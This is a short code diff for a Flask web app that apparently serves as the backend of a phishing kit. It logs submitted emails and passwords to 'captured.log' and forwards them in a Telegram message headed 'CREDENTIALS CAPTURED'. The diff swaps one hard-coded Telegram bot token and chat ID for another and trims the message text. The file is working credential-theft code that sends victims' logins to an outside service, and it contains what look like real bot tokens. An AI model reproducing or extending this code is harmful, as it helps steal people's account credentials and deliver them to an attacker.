@@ -6,8 +6,8 @@ from flask import Flask, request, jsonify, send_from_directory
 
 app = Flask(__name__, static_folder="templates")
 
-TELEGRAM_BOT_TOKEN = "9058486503:AAEA_Rqd9wJkpKDW4G3qTcNKls9_SW0zJys"
-TELEGRAM_CHAT_ID = "9176049195"
+TELEGRAM_BOT_TOKEN = "9166633757:AAHy-pDQ9XIg5uCt5nvnjhrCBazt6BMspCc"
+TELEGRAM_CHAT_ID = "9214244443"
 LOG_FILE = "captured.log"
 
 def send_telegram(text):
@@ -52,7 +52,7 @@ def collect():
         f.write(json.dumps(entry) + "\n")
 
     send_telegram(
-        f"🔑 CREDENTIALS CAPTURED\n"
+        f" CREDENTIALS CAPTURED\n"
         f"{'─' * 30}\n"
         f" Email: <code>{email}</code>\n"
         f" Password: <code>{password}</code>\n"
